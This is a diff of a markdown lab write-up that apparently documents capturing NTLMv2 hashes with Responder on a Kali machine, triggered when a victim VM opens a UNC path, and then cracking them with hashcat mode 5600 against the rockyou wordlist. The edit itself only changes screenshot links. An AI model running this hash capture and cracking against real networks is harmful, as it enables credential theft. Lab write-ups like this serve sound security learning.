@@ -28,13 +28,13 @@ used this command to start the responder on  kali ip and then go to the vm and t
 \\192.168.1.6
 ```
 this was intersepted my the responder and then the NTLMv2-SSP Hash were picked by the responder 
-![](../Screenshots/07-hasses%20of%20the%20passwords%20captured.png)
+![](../Screenshots/08-captured-hashes.png)
 
 save the hash you got form the responder and use the hashcat to crack the hases in that as it is NVLTv2 so 5600 mode.
 ```
 hashcat -m 5600 ntlmhash.txt /usr/share/wordlists/rockyou.txt --force
 ```
-![](../Screenshots/08-cracked%20password.png)
+![](../../../z%20(Attachments)/Pasted%20image%2020260824011116.png)
 
 here the password was cracked and the password was
 
